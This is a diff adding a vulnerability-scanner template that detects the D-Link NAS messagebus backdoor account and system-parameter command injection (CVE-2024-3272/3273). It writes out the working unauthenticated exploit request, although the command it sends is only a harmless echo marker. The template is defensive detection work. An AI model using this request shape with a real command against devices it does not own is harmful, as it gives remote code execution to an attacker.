@@ -1,0 +1,104 @@
+# D-Link DNS/DNR NAS — nas_sharing.cgi hard-coded backdoor account +
+# `system` parameter command injection (CVE-2024-3272 + CVE-2024-3273, SAP10383)
+#
+# Ported from OpenVAS/Greenbone NVT `2024/dlink/gb_dns_SAP10383_active.nasl`
+# (OID 1.3.6.1.4.1.25623.1.0.152068, GPL-2.0-only).
+#
+# EOL D-Link DNS-320L / DNS-325 / DNS-327L / DNS-340L (and DNR) NAS firmware ships
+# /cgi-bin/nas_sharing.cgi, which accepts the hard-coded account `messagebus`
+# with an EMPTY password (CVE-2024-3272) and, for cmd=15, base64-decodes the
+# `system` parameter and hands it to a shell (CVE-2024-3273). KEV, mass-exploited
+# by Mirai variants since April 2024. The SAP10383 advisory groups 18 further
+# CVEs (CVE-2024-3274, CVE-2024-7715, CVE-2024-78xx/79xx/81xx, CVE-2024-8461 —
+# buffer overflows, other injections, info disclosure); this feed exercises only
+# the two above, so only they are listed in `cves:`.
+#
+# Detection — same request as the NASL, with a benign command-substitution
+# collapse added on top of its random `echo` marker:
+#   1. `script` mints a per-run token `tok = rand_hex(16)` and the expected
+#      joined `marker = "NOCTIS" + tok`.
+#   2. The command is `echo<TAB>NOCTIS$()<tok>`. The TAB (0x09) separator is
+#      required, as in the NASL (the CGI mangles spaces). It is base64-encoded
+#      into `system=`, with `+ / =` percent-encoded so they survive the query.
+#   3. GET /cgi-bin/nas_sharing.cgi?user=messagebus&passwd=&cmd=15&system=<b64>
+#   4. Only a real shell collapses `NOCTIS$()<tok>` into the joined marker. The
+#      marker never appears in the request (it is base64-encoded and split by
+#      `$()`), so neither a reflection of the raw parameter nor of its decoded
+#      value can match. A patched device rejects the backdoor login.
+# The command is an inert `echo`: no file read or write, no network, nothing
+# persistent. It still executes on the target, hence `category: rce` +
+# `intrusive` so operators can exclude it.
+uid: c5cbd888-45a6-498c-a57f-20735020ba98
+name: "D-Link DNS/DNR NAS nas_sharing.cgi Backdoor Account + Command Injection (CVE-2024-3272, CVE-2024-3273)"
+description: |
+  Detects the D-Link DNS/DNR NAS hard-coded `messagebus` backdoor account
+  (CVE-2024-3272) chained with the `system` parameter command injection in
+  /cgi-bin/nas_sharing.cgi (CVE-2024-3273). A benign base64-encoded
+  `echo<TAB>NOCTIS$()<token>` command is sent through the backdoor account; the
+  finding fires only when a real shell collapses it into the per-run marker,
+  proving unauthenticated command execution (QoD 97).
+cves: [CVE-2024-3272, CVE-2024-3273]
+cvss: 9.8
+severity: critical
+confidence_base: 0.30
+category: rce
+tags: [dlink, dns-320l, dns-325, dns-327l, dns-340l, nas, backdoor, command-injection, rce, kev, intrusive, iot]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-3272"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-3273"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-3274"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-7715"
+  - "https://supportannouncement.us.dlink.com/security/publication.aspx?name=SAP10383"
+  - "https://github.com/Chocapikk/CVE-2024-3273"
+
+steps:
+  # Per-run token + expected joined marker. rand_hex(16) => 32 hex chars.
+  - id: gen-token
+    action: script
+    code: |
+      rand_hex(16)
+    store_as: tok
+
+  - id: gen-marker
+    action: script
+    code: |
+      "NOCTIS" + tok
+    store_as: marker
+
+  # base64("echo<TAB>NOCTIS$()<tok>"), then percent-encode the base64 chars that
+  # are not query-safe (`+` would otherwise decode to a space).
+  - id: gen-payload
+    action: script
+    code: |
+      let b64 = base64_encode("echo\tNOCTIS$()" + tok);
+      str_replace(str_replace(str_replace(b64, "+", "%2B"), "/", "%2F"), "=", "%3D")
+    store_as: payload
+
+  # Hard-coded `messagebus` account with an empty password (CVE-2024-3272),
+  # command in the base64 `system` parameter (CVE-2024-3273).
+  - id: inject
+    action: http_request
+    method: GET
+    path: "/cgi-bin/nas_sharing.cgi?user=messagebus&passwd=&cmd=15&system={{payload}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: resp
+
+  # Confirm: the joined per-run marker must be in the body. It only exists after
+  # a real shell collapsed `NOCTIS$()<tok>`.
+  - id: confirm
+    action: match
+    source: resp.body
+    pattern: "NOCTIS[0-9a-f]{32}"
+    condition: "resp.status == 200 && stridx(resp.body, marker) >= 0"
+    on_match:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "D-Link NAS nas_sharing.cgi backdoor account `messagebus` + `system` command injection confirmed: benign echo collapsed into the per-run marker {{marker}} in the response: {{resp.body}}"
+      stop: true
